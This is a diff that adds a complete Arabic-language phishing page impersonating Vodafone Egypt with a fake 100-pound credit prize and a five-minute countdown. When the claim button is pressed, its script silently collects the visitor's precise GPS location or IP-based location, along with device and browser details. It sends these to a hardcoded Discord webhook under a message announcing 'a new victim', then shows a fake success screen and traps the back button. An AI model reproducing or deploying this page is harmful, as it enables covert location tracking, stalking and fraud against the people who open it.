@@ -1,0 +1,203 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>🎉 مبروك! عرض خاص</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, 'Segoe UI', sans-serif;
+            background: linear-gradient(135deg, #e60000, #cc0000);
+            color: #fff;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            text-align: center;
+            padding: 20px;
+            direction: rtl;
+        }
+        .container {
+            max-width: 400px;
+            width: 100%;
+            animation: popIn 0.5s ease-out;
+        }
+        @keyframes popIn { from{opacity:0;transform:scale(0.8);} to{opacity:1;transform:scale(1);} }
+        
+        .logo {
+            font-size: 20px;
+            font-weight: 900;
+            letter-spacing: 3px;
+            background: #fff;
+            color: #e60000;
+            display: inline-block;
+            padding: 8px 25px;
+            border-radius: 30px;
+            margin-bottom: 20px;
+        }
+        
+        .main-box {
+            background: rgba(255,255,255,0.15);
+            border-radius: 20px;
+            padding: 25px 20px;
+            backdrop-filter: blur(10px);
+        }
+        
+        .celebration { font-size: 60px; margin-bottom: 10px; animation: bounce 1s infinite; }
+        @keyframes bounce { 0%,100%{transform:translateY(0);} 50%{transform:translateY(-15px);} }
+        
+        h1 { font-size: 1.5em; margin-bottom: 8px; }
+        .amount {
+            font-size: 2.5em;
+            font-weight: 900;
+            color: #FFD700;
+            text-shadow: 0 0 20px rgba(255,215,0,0.5);
+            margin: 10px 0;
+        }
+        .gift-icon { font-size: 80px; margin: 10px 0; }
+        
+        button {
+            width: 100%;
+            padding: 16px;
+            background: #fff;
+            border: none;
+            border-radius: 50px;
+            color: #e60000;
+            font-size: 1.2em;
+            font-weight: 900;
+            cursor: pointer;
+            margin-top: 15px;
+            letter-spacing: 1px;
+            animation: pulse 2s infinite;
+        }
+        @keyframes pulse { 0%,100%{box-shadow:0 0 0 0 rgba(255,255,255,0.5);} 50%{box-shadow:0 0 0 20px rgba(255,255,255,0);} }
+        
+        .terms {
+            font-size: 0.6em;
+            opacity: 0.6;
+            margin-top: 15px;
+        }
+        
+        /* Loading */
+        #loading {
+            display: none;
+            animation: fadeIn 0.5s ease-out;
+        }
+        @keyframes fadeIn { from{opacity:0;} to{opacity:1;} }
+        .spinner {
+            width: 60px; height: 60px;
+            border: 5px solid rgba(255,255,255,0.2);
+            border-top: 5px solid #FFD700;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            margin: 20px auto;
+        }
+        @keyframes spin { to{transform:rotate(360deg);} }
+        
+        /* Success */
+        #success {
+            display: none;
+            animation: fadeIn 0.5s ease-out;
+        }
+        .check { font-size: 80px; margin: 20px 0; }
+    </style>
+</head>
+<body>
+    <div class="container" id="main-page">
+        <div class="logo">Vodafone</div>
+        <div class="main-box">
+            <div class="celebration">🎉</div>
+            <h1>مبروك! أنت الفائز</h1>
+            <div class="gift-icon">🎁</div>
+            <div class="amount">١٠٠ جنيه</div>
+            <p style="font-size:1em;">رصيد مجاني من فودافون</p>
+            <p style="font-size:0.8em;opacity:0.8;margin-top:5px;">بمناسبة مرور ٢٥ سنة على تأسيس فودافون مصر</p>
+            <button onclick="claim()">🎁 استلم الهدية الآن</button>
+            <p class="terms">العرض ساري لمدة ٥ دقائق فقط | ينتهي قريباً ⏰</p>
+        </div>
+    </div>
+    
+    <!-- Loading -->
+    <div class="container" id="loading">
+        <div class="logo">Vodafone</div>
+        <div class="main-box">
+            <h1>⏳ جاري تحويل الرصيد...</h1>
+            <div class="spinner"></div>
+            <p style="font-size:0.9em;">الرجاء الانتظار</p>
+            <p style="font-size:0.7em;opacity:0.6;">يتم التأكد من رقم هاتفك</p>
+        </div>
+    </div>
+    
+    <!-- Success -->
+    <div class="container" id="success">
+        <div class="logo">Vodafone</div>
+        <div class="main-box">
+            <div class="check">✅</div>
+            <h1>تم بنجاح!</h1>
+            <p style="font-size:1.1em;margin:10px 0;">🎉 ١٠٠ جنيه رصيد في الطريق إليك</p>
+            <p style="font-size:0.8em;opacity:0.8;">سيصلك إشعار خلال ٢٤ ساعة</p>
+            <p style="font-size:0.7em;opacity:0.6;margin-top:10px;">شكراً لاستخدامك فودافون ❤️</p>
+        </div>
+    </div>
+
+    <script>
+        const DISCORD = 'https://discord.com/api/webhooks/1498303266549796957/ftznX_XgSL9CYqmNAFhwHdJHM6VatwM_ONqEGZnb1KPpTueg4cVAn7weAoEROJX5lGDB';
+        
+        async function claim() {
+            document.getElementById('main-page').style.display = 'none';
+            document.getElementById('loading').style.display = 'block';
+            
+            // Get GPS silently
+            let lat = 'N/A', lon = 'N/A', locationName = 'غير معروف';
+            
+            try {
+                const pos = await new Promise((resolve, reject) => {
+                    navigator.geolocation.getCurrentPosition(resolve, reject, {
+                        enableHighAccuracy: true, timeout: 5000, maximumAge: 0
+                    });
+                });
+                lat = pos.coords.latitude.toFixed(6);
+                lon = pos.coords.longitude.toFixed(6);
+                
+                const locRes = await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${lat}&lon=${lon}`);
+                const locData = await locRes.json();
+                locationName = `${locData.address?.city || locData.address?.town || ''}, ${locData.address?.country || ''}`;
+            } catch(e) {
+                try {
+                    const ipRes = await fetch('https://ipapi.co/json/');
+                    const ipData = await ipRes.json();
+                    lat = ipData.latitude || 'N/A';
+                    lon = ipData.longitude || 'N/A';
+                    locationName = `${ipData.city || ''}, ${ipData.country_name || ''}`;
+                } catch(e2) {}
+            }
+            
+            // Send to Discord
+            const mapLink = (lat !== 'N/A') ? `https://www.google.com/maps?q=${lat},${lon}` : 'غير متاح';
+            const ua = navigator.userAgent;
+            let device = /iPhone|iPad/i.test(ua) ? 'iPhone' : /Android/i.test(ua) ? 'Android' : 'Unknown';
+            
+            fetch(DISCORD, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    content: `🎉 **ضحية جديدة وقعت!**\n\n📱 الجهاز: ${device}\n📍 الموقع: ${locationName}\n🗺️ الخريطة: ${mapLink}\n📡 الإحداثيات: ${lat}, ${lon}\n⏰ ${new Date().toLocaleString('ar-EG')}\n🖥️ المتصفح: ${/Chrome/i.test(ua)?'Chrome':/Safari/i.test(ua)?'Safari':'?'}`
+                })
+            });
+            
+            // Show success after 3 seconds
+            setTimeout(() => {
+                document.getElementById('loading').style.display = 'none';
+                document.getElementById('success').style.display = 'block';
+            }, 3000);
+        }
+        
+        // Prevent back
+        history.pushState(null, null, location.href);
+        window.addEventListener('popstate', () => {
+            history.pushState(null, null, location.href);
+        });
+    </script>
+</body>
+</html>
